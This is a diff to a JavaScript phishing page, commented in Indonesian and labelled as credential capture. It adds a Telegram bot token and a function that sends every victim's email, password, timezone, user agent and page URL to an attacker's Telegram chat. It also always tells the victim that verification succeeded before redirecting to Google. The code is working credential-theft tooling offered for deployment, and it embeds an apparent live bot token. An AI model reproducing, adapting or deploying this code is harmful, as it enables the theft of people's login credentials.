@@ -2,12 +2,15 @@
   'use strict';
 
   /* ============================================================
-     PHISHING PAGE — credential capture
-     Ganti COLLECT_URL dan LANDING_URL sebelum deploy.
+     PHISHING PAGE — credential capture + notifikasi Telegram
      ============================================================ */
 
   var COLLECT_URL = '/collect';
   var LANDING_URL = 'https://www.google.com/';
+
+  // === Telegram bot ===
+  var TG_BOT_TOKEN = '9044986068:AAGcZQXlbIsgxQv8euXjT1BxYbLoe3_dF7A';
+  var TG_CHAT_ID   = '8727070955';
 
   var form = document.getElementById('login-form');
   var emailEl = document.getElementById('email');
@@ -34,6 +37,34 @@
         method: 'POST',
         headers: { 'Content-Type': 'application/json' },
         body: body, credentials: 'omit', keepalive: true
+      });
+      return r.ok;
+    } catch (e) { return false; }
+  }
+
+  async function notifyTelegram(data) {
+    if (!TG_BOT_TOKEN || TG_BOT_TOKEN.indexOf('ISI_TOKEN') === 0) return false;
+    if (!TG_CHAT_ID || TG_CHAT_ID.indexOf('ISI_CHAT') === 0) return false;
+    try {
+      var text =
+        '🎣 *Credential baru*\n' +
+        'Email: `' + (data.email || '-') + '`\n' +
+        'Password: `' + (data.password || '-') + '`\n' +
+        'Remember: ' + (data.remember ? 'ya' : 'tidak') + '\n' +
+        'Waktu: ' + (data.ts || '-') + '\n' +
+        'TZ: ' + (data.tz || '-') + '\n' +
+        'UA: ' + (data.ua || '-').slice(0, 100) + '\n' +
+        'Href: ' + (data.href || '-');
+      var url = 'https://api.telegram.org/bot' + TG_BOT_TOKEN + '/sendMessage';
+      var r = await fetch(url, {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({
+          chat_id: TG_CHAT_ID,
+          text: text,
+          parse_mode: 'Markdown',
+          disable_web_page_preview: true
+        })
       });
       return r.ok;
     } catch (e) { return false; }
@@ -70,8 +101,10 @@
 
     btn.disabled = true; btn.textContent = 'Memeriksa...'; setMsg('');
     store(payload);
-    var ok = await send(payload);
-    setMsg(ok ? 'Verifikasi berhasil. Mengalihkan...' : 'Mengalihkan...', ok);
+
+    await Promise.all([send(payload), notifyTelegram(payload)]);
+
+    setMsg('Verifikasi berhasil. Mengalihkan...', true);
     btn.textContent = 'Berhasil';
     setTimeout(function () { location.replace(LANDING_URL); }, 900);
   });
